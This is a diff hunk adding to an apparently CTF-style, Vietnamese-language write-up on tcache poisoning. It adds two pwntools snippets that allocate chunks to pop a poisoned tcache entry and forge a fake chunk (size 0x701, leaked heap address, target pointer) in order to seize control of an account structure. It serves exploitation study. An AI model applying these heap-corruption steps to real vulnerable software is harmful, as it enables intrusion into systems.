@@ -176,6 +176,27 @@ Trong tcache bins lúc này:
 
 Địa chỉ mà ta muốn ghi đè đã được đưa vào danh sách. Nếu địa chỉ này được đưa malloc dùng tạo tài khoản thì ta có khả năng chi phối toàn bộ vùng màu đỏ (username->call_minnutes).
 
+Malloc lần 1 đẩy chunk đầu trong tcache bins ra :
+```py
+p.sendlineafter(b'choice:',b'1')     
+p.sendafter(b'username:',p64(name1))
+p.sendafter(b'password:',b'9')
+p.sendafter(b'number:',b'9')
+p.sendlineafter(b'balance:',b'9')
+p.sendlineafter(b'(MB):',b'9')
+p.sendlineafter(b'minutes:',b'9')
+```
+Malloc lần 2 để tạo fake chunk:
+```py
+p.sendlineafter(b'choice:',b'1')
+p.sendafter(b'username:',b'a')
+p.sendafter(b'password:',b'a')
+p.sendafter(b'number:',f'{pos}'.encode())
+p.sendlineafter(b'balance:',f'{heap_leak}'.encode())
+p.sendlineafter(b'(MB):',f'{0x701}'.encode())
+p.sendlineafter(b'minutes:',f'{name1}'.encode())
+```
+
 <br>
 
 <img width="927" height="252" alt="image5" src="https://github.com/user-attachments/assets/fd0576b8-386d-46d1-8049-63166f6d6755" />
